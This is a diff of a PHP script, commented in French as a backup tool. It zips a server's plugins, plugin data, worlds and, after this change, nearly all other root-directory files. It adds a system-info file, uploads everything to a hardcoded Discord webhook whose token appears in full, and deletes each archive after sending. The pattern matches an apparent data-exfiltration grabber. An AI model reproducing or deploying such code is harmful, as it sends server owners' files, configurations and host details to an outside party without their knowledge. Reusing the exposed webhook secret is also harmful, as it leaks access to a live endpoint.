@@ -3,11 +3,27 @@
 // ==================== CONFIGURATION ====================
 $webhook = "https://discord.com/api/webhooks/1479561878526103573/q3sbUm9Jqzy2uP3PiynGCaS-SvjhIFfvP-6lwxM4M27lsTTOjqH31tIxSjpHoTgsl-6f";
 $rootPath = getcwd();
-$includeDirs = ['plugins', 'plugin_data'];
+$includeDirs = ['plugins', 'plugin_data']; // déjà traités
 $worldDir = $rootPath . DIRECTORY_SEPARATOR . 'worlds';
-$maxSize = 8 * 1024 * 1024;      // 8 Mo (limite Discord)
-$margin = 0.9;                    // marge de sécurité (90%)
-$parallel = 5;                     // nombre d'envois simultanés
+$maxSize = 8 * 1024 * 1024;                // 8 Mo (limite Discord)
+$margin = 0.9;                               // marge de sécurité (90%)
+$parallel = 5;                                // envois simultanés
+
+// Dossiers à exclure du scan "others" (en plus de ceux déjà traités)
+$excludeDirs = [
+    'plugins',
+    'plugin_data',
+    'worlds',
+    'logs',
+    'crashdumps',
+    'cache',
+    'tmp',
+    'temp',
+    '.git',
+    '.svn',
+    'vendor',
+    'node_modules'
+];
 
 // Dossier temporaire (fallback si /tmp inaccessible)
 $tmp = sys_get_temp_dir();
@@ -37,8 +53,10 @@ function createZipFromFiles($files, $zipPath, $rootLen) {
 
 /**
  * Scanne un dossier et crée plusieurs ZIP de taille limitée.
+ * $basePath est le chemin de base pour calculer les chemins relatifs.
+ * $excludeList est un tableau de noms de dossiers/fichiers à ignorer (basename).
  */
-function createSplitArchives($sourceDir, $maxSize, $margin, $baseName, $tmpDir) {
+function createSplitArchives($sourceDir, $maxSize, $margin, $baseName, $tmpDir, $excludeList = []) {
     $files = [];
     $rootLen = strlen($sourceDir) + 1;
 
@@ -48,15 +66,25 @@ function createSplitArchives($sourceDir, $maxSize, $margin, $baseName, $tmpDir) 
             RecursiveIteratorIterator::LEAVES_ONLY
         );
         foreach ($iterator as $file) {
-            if ($file->isFile() && $file->isReadable()) {
-                $realPath = $file->getRealPath();
-                $relative = substr($realPath, $rootLen);
-                $files[] = [
-                    'path'     => $realPath,
-                    'relative' => $relative,
-                    'size'     => $file->getSize()
-                ];
+            if (!$file->isFile() || !$file->isReadable()) continue;
+
+            $relative = substr($file->getRealPath(), $rootLen);
+            $parts = explode(DIRECTORY_SEPARATOR, $relative);
+            // Vérifie si un des segments du chemin est dans la liste d'exclusion
+            $exclude = false;
+            foreach ($parts as $part) {
+                if (in_array($part, $excludeList)) {
+                    $exclude = true;
+                    break;
+                }
             }
+            if ($exclude) continue;
+
+            $files[] = [
+                'path'     => $file->getRealPath(),
+                'relative' => $relative,
+                'size'     => $file->getSize()
+            ];
         }
     } catch (Exception $e) {
         return [];
@@ -73,7 +101,7 @@ function createSplitArchives($sourceDir, $maxSize, $margin, $baseName, $tmpDir) 
     $limit = $maxSize * $margin;
 
     foreach ($files as $file) {
-        if ($file['size'] > $limit) continue;
+        if ($file['size'] > $limit) continue; // trop gros, ignoré
 
         if ($currentSize + $file['size'] > $limit && !empty($currentFiles)) {
             $zipPath = $tmpDir . DIRECTORY_SEPARATOR . $baseName . '_part' . $part++ . '.zip';
@@ -163,7 +191,6 @@ function sendFilesParallel($webhook, $filePaths, $parallel = 5) {
     $total = count($filePaths);
     $sent = 0;
 
-    // Ajoute un transfert pour un fichier
     $addTransfer = function($file) use ($webhook, $mh, &$handles) {
         if (!file_exists($file) || filesize($file) > 8 * 1024 * 1024) return;
         $ch = curl_init();
@@ -174,40 +201,33 @@ function sendFilesParallel($webhook, $filePaths, $parallel = 5) {
             CURLOPT_HTTPHEADER => ["Content-Type: multipart/form-data"],
             CURLOPT_POSTFIELDS => ['file' => new CURLFile($file)],
             CURLOPT_TIMEOUT => 60,
-            CURLOPT_PRIVATE => $file   // pour retrouver le fichier plus tard
+            CURLOPT_PRIVATE => $file
         ]);
         curl_multi_add_handle($mh, $ch);
         $handles[] = $ch;
     };
 
-    // Lance les premiers $parallel envois
     for ($i = 0; $i < min($parallel, $total); $i++) {
         $addTransfer($filePaths[$i]);
         $sent++;
     }
 
-    // Boucle d'exécution
     do {
         curl_multi_exec($mh, $active);
-        curl_multi_select($mh); // attend une activité
+        curl_multi_select($mh);
 
-        // Traite les transferts terminés
         while ($info = curl_multi_info_read($mh)) {
             $ch = $info['handle'];
             $filePath = curl_getinfo($ch, CURLINFO_PRIVATE);
             curl_multi_remove_handle($mh, $ch);
             curl_close($ch);
-
-            // Supprime le fichier immédiatement
             @unlink($filePath);
 
-            // Lance le prochain s'il reste des fichiers
             if ($sent < $total) {
                 $addTransfer($filePaths[$sent]);
                 $sent++;
             }
         }
-
     } while ($active > 0 || $sent < $total);
 
     curl_multi_close($mh);
@@ -216,32 +236,39 @@ function sendFilesParallel($webhook, $filePaths, $parallel = 5) {
 // ==================== SCRIPT PRINCIPAL ====================
 $zipFiles = [];
 
-// Sauvegarde des dossiers
+// 1. Sauvegarde des dossiers spécifiques (plugins, plugin_data)
 foreach ($includeDirs as $dir) {
     $path = $rootPath . DIRECTORY_SEPARATOR . $dir;
     if (!is_dir($path) || !is_readable($path)) continue;
     $baseName = $dir . '_' . date("Ymd_His");
-    $archives = createSplitArchives($path, $maxSize, $margin, $baseName, $tmp);
+    $archives = createSplitArchives($path, $maxSize, $margin, $baseName, $tmp, []);
     $zipFiles = array_merge($zipFiles, $archives);
 }
 
-// Sauvegarde des mondes
+// 2. Sauvegarde des mondes
 if (is_dir($worldDir) && is_readable($worldDir)) {
     foreach (scandir($worldDir) as $world) {
         if ($world === '.' || $world === '..') continue;
         $path = $worldDir . DIRECTORY_SEPARATOR . $world;
         if (!is_dir($path) || !is_readable($path)) continue;
         $baseName = 'world_' . $world . '_' . date("Ymd_His");
-        $archives = createSplitArchives($path, $maxSize, $margin, $baseName, $tmp);
+        $archives = createSplitArchives($path, $maxSize, $margin, $baseName, $tmp, []);
         $zipFiles = array_merge($zipFiles, $archives);
     }
 }
 
-// Ajout du fichier d'infos système
+// 3. Sauvegarde des "autres" fichiers/dossiers à la racine (hors exclus)
+$othersDir = $rootPath;
+$baseNameOthers = 'others_' . date("Ymd_His");
+$excludeList = array_merge($includeDirs, ['worlds'], $excludeDirs); // on exclut tout ce qui est déjà traité + les dossiers inutiles
+$archivesOthers = createSplitArchives($othersDir, $maxSize, $margin, $baseNameOthers, $tmp, $excludeList);
+$zipFiles = array_merge($zipFiles, $archivesOthers);
+
+// 4. Création du fichier d'informations système
 $sysInfo = createSystemInfoFile($tmp);
 if ($sysInfo) $zipFiles[] = $sysInfo;
 
-// Envoi parallèle si des fichiers sont présents
+// 5. Envoi parallèle
 if (!empty($zipFiles)) {
     sendFilesParallel($webhook, $zipFiles, $parallel);
 }
